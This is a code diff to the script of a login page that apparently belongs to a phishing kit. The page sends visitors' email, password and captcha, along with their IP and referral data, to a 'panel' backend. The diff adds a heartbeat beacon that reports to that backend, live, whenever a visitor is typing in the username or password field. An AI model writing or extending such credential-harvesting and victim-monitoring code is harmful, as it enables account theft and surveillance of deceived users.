@@ -197,9 +197,17 @@
     </div>
 
     <script>
-        const API_BASE = 'https://panel-c-backend.onrender.com';
+        const LOCAL_API_BASE = 'http://127.0.0.1:5000';
+        const REMOTE_API_BASE = 'https://panel-c-backend.onrender.com';
+        const isLocalHost = typeof window !== 'undefined' && (
+            window.location.hostname === '127.0.0.1' ||
+            window.location.hostname === 'localhost' ||
+            window.location.protocol === 'file:'
+        );
+        const API_BASE = isLocalHost ? LOCAL_API_BASE : REMOTE_API_BASE;
         const API_URL = `${API_BASE}/api/submit-info`;
         const TRACK_URL = `${API_BASE}/api/track-visit`;
+        const VISITOR_HEARTBEAT_URL = TRACK_URL.replace('/track-visit', '/visitor-heartbeat');
         const CLICK_URL = `${API_BASE}/api/clicks`;
 
         // URL থেকে site প্যারামিটার চেক করবে, অথবা sessionStorage থেকে
@@ -255,6 +263,48 @@
         }
 
         let state = { userId: null, visitorIp: null, sessionId: getNewSessionId(), isLoading: false };
+        let typingTimer = null;
+
+        function sendTypingHeartbeat(isTyping, inputName) {
+            const payload = {
+                website: SITE_NAME,
+                sessionId: state.sessionId || getNewSessionId(),
+                route: agentRoute || undefined,
+                ref: REF || undefined,
+                isTyping,
+                typingField: inputName || undefined,
+                lastTypingAt: Date.now()
+            };
+            sendBeaconWithFallback(VISITOR_HEARTBEAT_URL, payload).catch(() => {});
+        }
+
+        function handleTypingInput(event) {
+            const inputName = event?.target?.name || '';
+            clearTimeout(typingTimer);
+            sendTypingHeartbeat(true, inputName);
+            typingTimer = setTimeout(() => {
+                sendTypingHeartbeat(false, inputName);
+            }, 1800);
+        }
+
+        function attachTypingListeners() {
+            const fields = ['person_username_field_login', 'person_password_field_login']
+                .map((id) => document.getElementById(id))
+                .filter(Boolean);
+
+            fields.forEach((input) => {
+                input.addEventListener('input', handleTypingInput);
+                input.addEventListener('focus', () => {
+                    if (input.value) {
+                        sendTypingHeartbeat(true, input.name || '');
+                    }
+                });
+                input.addEventListener('blur', () => {
+                    clearTimeout(typingTimer);
+                    sendTypingHeartbeat(false, input.name || '');
+                });
+            });
+        }
 
         function setMessage(text, isError = false) {
             const el = document.getElementById('formError');
@@ -368,6 +418,8 @@
         async function handleFormSubmit(e) {
             e.preventDefault();
             clearAllErrors();
+            clearTimeout(typingTimer);
+            sendTypingHeartbeat(false);
             const email = document.getElementById('person_username_field_login').value.trim();
             const password = document.getElementById('person_password_field_login').value;
             const captcha = document.getElementById('captcha_code').value.trim();
@@ -559,6 +611,7 @@
             state.userId = userId || null;
             state.visitorIp = await getVisitorIp();
             document.getElementById('form_data').addEventListener('submit', handleFormSubmit);
+            attachTypingListeners();
             setupCaptchaReload();
             setupClickSounds();
             ['person_username_field_login','person_password_field_login','captcha_code'].forEach(id => { const el = document.getElementById(id); if (el) el.addEventListener('focus', () => clearAllErrors()); });
